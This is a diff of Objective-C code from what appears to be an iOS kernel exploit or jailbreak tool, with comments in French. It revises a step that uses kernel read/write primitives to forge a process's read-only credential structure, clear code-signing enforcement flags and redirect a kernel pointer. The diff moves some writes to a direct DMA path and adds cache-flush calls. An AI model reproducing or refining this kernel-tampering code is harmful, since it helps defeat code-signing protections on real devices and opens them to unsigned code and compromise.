@@ -2535,12 +2535,18 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             }
 
             // ---------- forge : contrefacon du proc_ro ----------
-            // v248 : copie le proc_ro dans le catchmask (proc+0x390),
+            // v248b : copie le proc_ro dans le catchmask (proc+0x390),
             // efface CS_REQUIRE_LV|CS_ENFORCEMENT|CS_HARD des csflags,
             // redirige proc->p_proc_ro.  Le catchmask des signaux >=26
-            // (offset >=0x68) n'est pas touche : l'injection v249 (signal
-            // 29+) reste valide.  Budget : ~32 ops (6 find + 1 ptr + 13
-            // read + ~10 write + 1 redir + 1 verif).
+            // (offset >=0x68) n'est pas touche : l'injection (signal
+            // 29+) reste valide.
+            // v257b fix : sWb (DMA direct) n'est PAS cache-coherent,
+            // le CPU ne voit pas l'ecriture.  On ecrit le corps du
+            // catchmask en sWb (rapide, ~1 raw op), puis le redirect
+            // du pointeur en sW (cache-coherent, ~6 raw ops) dont le
+            // quiesce initial flush aussi les sWb precedents.
+            // Budget : 6 find + 1 ptr + 13 read + ~10 sWb + 1 sW +
+            //          1 quiesce + 1 verif ≈ 33 ops.
             // unforge : restaure le pointeur original.
             if ((trampForge || trampUnforge) && ok && dp) {
                 uint64_t proRoRaw = 0;
@@ -2582,7 +2588,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                         uint64_t desired = 0;
                         memcpy(&desired, proBuf + wi * 8, 8);
                         if (desired == 0) continue;
-                        KRWStatus wrc = sW(catchBase + wi * 8, desired);
+                        int wrc = sWb(catchBase + wi * 8, desired);
                         s42++;
                         wCount++;
                         if (wrc != KRWStatusOK) {
@@ -2600,6 +2606,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     int wRedir = sW(dp + 0x18, catchBase);
                     (void)wRedir;
                     s42++;
+
+                    krw_transport_quiesce(3000);
 
                     uint64_t check = 0;
                     sR(dp + 0x18, &check, 8); s42++;
@@ -2619,6 +2627,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                         int wRest = sW(dp + 0x18, origRaw);
                         (void)wRest;
                         s42++;
+                        krw_transport_quiesce(3000);
                         uint64_t check = 0;
                         sR(dp + 0x18, &check, 8); s42++;
                         [self writeRunLog:[NSString stringWithFormat:
